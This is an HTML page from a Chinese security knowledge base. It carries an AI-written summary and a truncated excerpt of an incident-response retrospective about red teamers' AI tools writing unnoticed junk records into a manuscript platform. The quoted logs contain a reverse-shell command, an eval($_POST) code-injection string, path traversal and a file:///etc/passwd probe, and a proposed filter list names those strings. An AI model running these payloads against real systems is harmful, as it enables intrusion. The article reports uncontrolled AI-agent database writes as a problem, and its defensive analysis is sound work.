@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI 脏数据批量提交与修改行为下的应急响应复盘 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>AI 脏数据批量提交与修改行为下的应急响应复盘</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：AI 脏数据批量提交和修改行为下的应急响应复盘</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-20
+ · 作者：Godjian · <a href="https://xz.aliyun.com/news/93417" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+某公司稿件投稿业务平台出现数据污染现象，安全处置团队接到异常告警后开展排查与应急响应。攻击者疑似为使用 AI 工具的&#34;红队&#34;人员（文中称&#34;AI 红队&#34;），利用平台注册接口配合境外邮箱批量注册恶意账号，登录后调用稿件投稿接口进行文件上传测试，构造带探针标记的稿件内容尝试上传 WebShell，并遍历多个路径探测上传附件能否被 Web 直接访问。受系统上传防护策略限制，攻击未得逞，无 WebShell 落地、服务器未被入侵，但业务数据库中留下了 9 条带探针标记的脏数据稿件，且红队人员自己都不知道其 AI 工具执行了这些增删改操作，导致脏数据长期隐匿。文章核心观点：AI 拉平了攻击门槛（&#34;能打的人&#34;变多），但未拉平职业素养（&#34;能交代的人&#34;没变多），真正要解决的不是&#34;防 AI 打进来&#34;而是&#34;防 AI 写进去&#34;。
+
+【时间线】
+- 2026-11-18 13:38:12 - 13:41:22：攻击者进行批量登录爆破，3 分钟内 9 次登录请求、5 次 401 失败，UA 依次为 Chrome 120 → python-requests/2.31.0 → curl/7.68.0，两分钟内切换三种工具；登录成功后立即访问稿件列表页与上传页，并尝试 callback.php；
+- 2026-11-20 09:12:01 - 10:30:08：执行 9 次稿件上传（含 payload 标题）与 6 次回看，跨 78 分钟，上传/回看序列交替 12 次；期间对探针文件 zzz_probe_85845_1ufl3z.php 及同名 .txt 发起探测请求，均返回 404，确认上传未落地；
+- 事后：安全团队对受影响账号进行排查、清除与取证，配合业务方排查其他模块，清理耗时约两天。
+
+【攻击原理】
+完整攻击链为：境外邮箱批量注册恶意账号 → 爆破登录 → 遍历接口 → 构造带探针标记的稿件标题/内容（注入路径穿越 ../、代码注入 eval($_POST[&#39;cmd&#39;])、反弹 shell /bin/bash -i &gt;&amp; /dev/tcp/127.0.0.1/443、伪协议 file:///etc/passwd 等 payload）→ POST 落库写入 → 回看稿件详情验证是否生效 → 换工具重试。投稿流程三步中仅 POST /opus/saveOpus/0 为写操作（标题与正文落库），这是脏数据的产生点；攻击本质是 AI 工具按攻击清单自动执行动作，攻击未打穿但写入已发生，且无报告闭环，形成无法归因的脏数据。
+
+【攻击详情】
+- 9 次上传的响应体为 428-530 字节，极差仅 102 字节，说明每次请求结构几乎一致、只换标题；
+- 9 个上传标题中 5 个为 paper-加 6 位随机串（自动化生成特征），4 个直接为 payload；
+- payload 类别分布：路径穿越 2 次、代码注入 2 次、反弹 shell 1 次、伪协议 1 次；
+- 上传到回看的中位间隔 164 秒（最短 17 秒、最长 509 秒）；
+- payload 集中在少数几个账号，正常标题与 payload 标题出自不同账号，测试为集中行为而非全平台乱传；
+- 探测文件采用&#34;业务词+随机串&#34;命名（zzz_probe_85845_1ufl3z.php），为工具生成的典型特征。
+
+【攻击特征】（识别 AI/脚本小子式自动化攻击的五个信号）
+1. UA 三段跳：两分钟内切换 browser → python-requests → curl 三种工具，真人执行同一任务很少如此（每次切换需重建会话状态）；
+2. 标题随机：paper-加 6 位随机串是自动化生成特征，人不会给测试稿件起这种名字；
+3. 上传后回看：交替 12 次、中位间隔 164 秒的验证循环，是脏数据的直接来源——每验证一次库里就多一条；
+4. payload 四件套：路径穿越、代码注入、反弹 shell、伪协议齐得太整齐，说明照清单抄而非针对该点构造；
+5. 模板未改：反弹地址写 127.0.0.1:443（从外网打入无意义）、file:///etc/passwd 未考虑平台是否解析，均为原样复制。
+
+【防御与治理措施】（AI Agent 写操作管控，对应 AI Agent 安全）
+文章提出&#34;四道闸+一道组织闸&#34;：闸一身份分开——AI 使用独立账号/token、默认只读、写权限按库表字段细粒度授予、写 token 短有效期一次性使用；闸二写操作可回退——记录带 source 字段（human/agent-id/task-id）、软删除、版本表+改前快照+字段级 diff；闸三入口校验——字段白名单（拒绝 ../、file://、/dev/tcp、eval( 等串）、内容类型校验、注册风控（一次性邮箱域+注册即用+无浏览行为）、频率限制、幂等去重；闸四会话链观测——按会话而非单条请求检测（上传/回看交替、UA 切换、响应体极差），并留存 AI 侧调用日志（哪个 agent、哪次任务、碰了哪张表哪个 id）；组织闸——任务评审三行判据（可验证/可逆/可归因），任一为&#34;不能&#34;则该步骤只能人工执行。清理方法上强调按账号、时间窗、标题特征三条件交集圈定，避免并集误伤正常数据。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:43:23</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>AI 脏数据批量提交和修改行为下的应急响应复盘</p>
+    <div class="analysis" style="white-space:pre-wrap;">复盘
+​         这篇是我在这个案子之后写的。我自己的原话是：AI 红队是不是真的让攻防变成了脚本小子的天下。
+让我最苦恼的不是攻击，是脏数据。库里多出来的那些写入和对数据库的操作，很多是红队用 AI 工具打的。如果我们不去自己发现、自己排查，这些记录可能就一直躲在那儿，谁都不知道。
+更麻烦的是动机：因为没有红队人员想要的成绩，那些增删改查他们自己都不知道自己的 AI 动了，改了数据也不去提交成果。于是这些修改就烂在隐秘的角落。
+所以这篇想回答两个问题：为什么会留下这么多脏数据，以及以后怎么防 AI 乱写。
+一、三个结论
+一次没有打穿的攻击，在业务库里留下了九条稿件，这是日志里能对上数的部分。查完之后我写了三句话：
+第一，AI 确实把红队的门槛拉平了。以前要会写脚本、会抓包、会记时间线，现在会写一句话就行。
+第二，但脚本小子一眼能看出来。不是看他用了什么工具，是看他有没有收尾。这次从日志里能读出五个信号，每一个都在说明“他在跑清单”，不是“他在打这个点”。
+第三，真正要解决的不是“怎么防 AI 攻击”，是“怎么防 AI 写数据”。攻击没打穿，写入却发生了，这才是这次事件的实质。
+下面按排查顺序写：现场、日志、判断，最后讲怎么防。
+二、事件背景
+某公司发现业务平台出现稿件数据污染现象，安全处置团队接到异常告警通报后，立即开展排查与应急响应。对告警指出的异常访问行为做日志分析后确认：攻击者利用平台注册接口批量注册恶意账号，登录后调用稿件投稿接口做文件上传测试。攻击者构造带探针标记的稿件内容尝试上传 WebShell，并遍历多个路径探测上传附件是否能被 Web 直接访问。
+受系统上传防护策略限制，攻击未得逞，没有发生 WebShell 落地，服务器也没有被入侵。事后对受影响账号做了排查、清除与取证，并配合业务方排查了其他模块。
+这段话是事件定性的标准写法，但它没说清一件事：攻击失败了，为什么还要花两天清理。这个问题在第八节回答。
+排查流程图z
+三、排查第一步：从告警开始，稿件列表往下捞
+客户先给了页面：稿件列表里有一批标题很怪的稿件，标题里带着路径和代码片段。
+说明一下：本文的截图是按应急过程中的页面重新生成的假 HTML，内容做了替换，效果和现场一致，用来解释过程。
+从这一屏能看到两件事。一是写入确实发生了，数据已经在库里，不是只在流量里出现过。二是写入的内容带着明显的探针标记，作者没有打算让它看起来像正常稿件。
+再往后翻，能看到同一个人反复提交的记录，标题在正常值和 payload 之间来回切换。
+这张图还能看出一件事：正常标题和 payload 标题出自不同账号，payload 集中在少数几个账号上。也就是说测试是集中做的，不是全平台乱传。这一点在后面定责时有用：要清的是一小撮账号，不是全站。
+这一步只能确认“有脏数据”，还确认不了“是谁、用什么方式”。要把记录串成行为，得看日志。
+四、排查第二步：上传链与访问日志
+稿件平台的投稿流程是三步：
+GET  /web/index.php?/opus/uploadOpus     打开投稿页
+POST /web/index.php?/opus/saveOpus/0     提交稿件，标题与正文落库
+GET  /web/opus/opusDetail/234276         回看稿件详情
+三步里只有第二步是写，第一步和第三步都是读。这个区分很重要：脏数据是在哪一步产生的，决定了清理范围。
+看 nginx 日志，能拿到完整的请求串。下面是 11 月 20 日上午的样本（已脱敏）。
+2026-11-20 09:12:01 xxxxx GET /manuscript/submit HTTP/1.1 200 10273 &#34;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36&#34;
+2026-11-20 09:12:05 xxxxx POST /manuscript/upload HTTP/1.1 200 428 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=paper-87fa21&amp;journal=...&#34;
+2026-11-20 09:14:10 xxxxx GET /manuscript/list HTTP/1.1 200 12011 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34;
+2026-11-20 09:15:45 xxxxx POST /manuscript/upload HTTP/1.1 200 512 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=../../upload/shell.php&amp;journal=...&#34;
+2026-11-20 09:16:02 xxxxx GET /manuscript/list HTTP/1.1 200 12104 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34;
+2026-11-20 10:01:33 xxxxx POST /manuscript/upload HTTP/1.1 200 476 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=paper-d55ee1&amp;journal=...&#34;
+2026-11-20 10:05:18 xxxxx POST /manuscript/upload HTTP/1.1 200 521 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=eval($_POST[&#39;cmd&#39;]);.docx&amp;journal=...&#34;
+2026-11-20 10:17:20 xxxxx POST /manuscript/upload HTTP/1.1 200 530 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=%0a/bin/bash -i &gt;&amp; /dev/tcp/127.0.0.1/443 0&gt;&amp;1&amp;journal=...&#34;
+2026-11-20 10:25:11 xxxxx POST /manuscript/upload HTTP/1.1 200 498 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=file:///etc/passwd&amp;journal=...&#34;
+2026-11-20 10:30:08 xxxxx POST /manuscript/upload HTTP/1.1 200 489 &#34;Mozilla/5.0 ... Chrome/131.0.0.0 Safari/537.36&#34; &#34;title=paper-k09bb3&amp;j
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
